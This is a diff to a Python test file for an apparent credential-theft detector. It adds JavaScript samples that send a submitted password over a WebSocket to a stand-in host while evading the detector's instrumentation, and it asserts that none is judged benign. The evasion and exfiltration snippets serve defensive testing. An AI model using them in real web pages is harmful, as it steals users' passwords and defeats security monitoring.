@@ -103,6 +103,17 @@ def test_a_password_in_a_websocket_address_accuses_without_being_copied():
     assert _sent(result) == [("wss://vol.example/p", "GET")] and result.verdict == "suspicious"
 
 
+@pytest.mark.parametrize("script", [
+    f"""f.onsubmit = e => {{ e.preventDefault(); const i = document.body.appendChild(document.createElement('iframe'));
+const w = new i.contentWindow.WebSocket({_SOCKET}); w.onopen = () => w.send(f.p.value) }}""",
+    f"const Own = WebSocket; f.onsubmit = e => {{ e.preventDefault(); const w = new Own({_SOCKET}); w.onopen = () => w.send(f.p.value) }}",
+    f"const own = WebSocket.prototype.send; f.onsubmit = e => {{ e.preventDefault(); WebSocket.prototype.send = own; new WebSocket({_SOCKET}) }}",
+    "Object.freeze(WebSocket.prototype)", "window.WebSocket = undefined", "JSON.stringify = () => '?'",
+], ids=["iframe neuve", "constructeur gardé", "écoute retirée", "écoute refusée", "WebSocket effacé", "relevé truqué"])
+def test_a_page_that_escapes_the_listening_is_never_benign(script):
+    assert _judge(script).verdict != "benign"
+
+
 def test_a_websocket_that_carries_no_password_does_not_accuse():
     result = _judge("const go = () => { const w = new WebSocket('wss://aide.example/chat'); w.onopen = () => w.send('bonjour');"
                     "w.onclose = () => setTimeout(go, 100) }; go()")
